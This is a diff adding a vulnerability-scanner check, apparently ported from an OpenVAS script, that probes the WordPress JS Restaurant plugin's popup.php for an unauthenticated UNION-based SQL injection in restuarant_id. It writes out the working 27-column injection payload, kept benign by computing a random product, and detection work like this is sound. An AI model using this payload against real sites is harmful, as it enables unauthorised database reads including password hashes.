@@ -1,0 +1,95 @@
+# WordPress JS Restaurant plugin restuarant_id SQL injection
+#
+# popup.php of the JS Restaurant plugin (wp-content/plugins/js-restaurant) puts the restuarant_id parameter (the
+# misspelling is the plugin's own) into a SELECT of 27 columns without escaping it, with no login:
+#   js-restaurant/popup.php?restuarant_id=-2 UNION SELECT 1,<x>,3,4,...,27
+#
+# Detection (benign, read-only - no table is read): for the web root, /wordpress, /wp and /blog, GET the URL
+# above with <x> = CONCAT(0x4e4f43544953,<a>*<b>,0x454e44) for two random 6-digit numbers. The product computed
+# by the database ("NOCTIS<a*b>END") in the reply proves the injection (QoD 97). The value of a constant
+# multiplication cannot come from the request itself, so a page that echoes the query is not reported.
+#
+# Improvement over the source NASL: it injects a fixed hex-encoded string and selects from wp_users, which fails
+# when the table prefix is not wp_; the feed has the database compute a random product and reads no table.
+# The vulnerability has no CVE, so the feed has no cvss.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_wp_js_restaurant_sql_inj_vuln.nasl (GPL-2.0-only).
+uid: 5eb9f324-f875-4046-98cb-16c6ac3299b5
+name: "WordPress JS Restaurant restuarant_id SQL injection"
+description: |
+  Tests the WordPress JS Restaurant plugin for the unauthenticated SQL injection in the restuarant_id parameter of
+  popup.php. In the web root and under /wordpress, /wp and /blog, the feed sends a UNION SELECT of 27 columns, the
+  second the concatenation of a marker and the product of two random numbers, and looks for the product computed
+  by the database in the reply. Nothing is read from a table and nothing is written.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [wordpress, wordpress-plugin, js-restaurant, sqli, sql-injection, mysql, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=wordpress+js+restaurant"
+  # OpenVAS/Greenbone NASL 2013/gb_wp_js_restaurant_sql_inj_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen-proof
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      let c = "CONCAT(0x4e4f43544953," + a + "*" + b + ",0x454e44)";
+      #{ want: "NOCTIS" + (a * b) + "END",
+         expr: a + "*" + b,
+         union: "-2/**/union/**/select/**/1," + c + ",3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27--%20" }
+    store_as: sc
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: ""
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: v
+      over:
+        - {dir: ""}
+        - {dir: "/wordpress"}
+        - {dir: "/wp"}
+        - {dir: "/blog"}
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "{{v.dir}}/wp-content/plugins/js-restaurant/popup.php?restuarant_id={{sc.union}}"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    condition: 'hit == ""'
+    store_as: r
+
+  - id: check
+    action: script
+    condition: 'hit == ""'
+    code: |
+      let body = if type_of(r.body) == "string" { r.body } else { "" };
+      if body.contains(sc.want) { "union" } else { "" }
+    store_as: hit
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^union$"
+    on_match:
+      finding:
+        title: "WordPress JS Restaurant restuarant_id SQL injection"
+        description: "An unauthenticated request to js-restaurant/popup.php with the restuarant_id parameter set to a UNION SELECT of a multiplication of two random numbers returned the product computed by the database: the parameter reaches the SQL query unescaped, so an attacker can read the whole WordPress database, user password hashes included."
+        remediation: "Update or remove the JS Restaurant plugin, or make it cast restuarant_id to an integer before building its query."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "{{v.dir}}/wp-content/plugins/js-restaurant/popup.php?restuarant_id=-2 UNION SELECT 1,CONCAT(0x4e4f43544953,{{sc.expr}},0x454e44),3,...,27-- returned the database-computed value {{sc.want}}"
+      stop: true
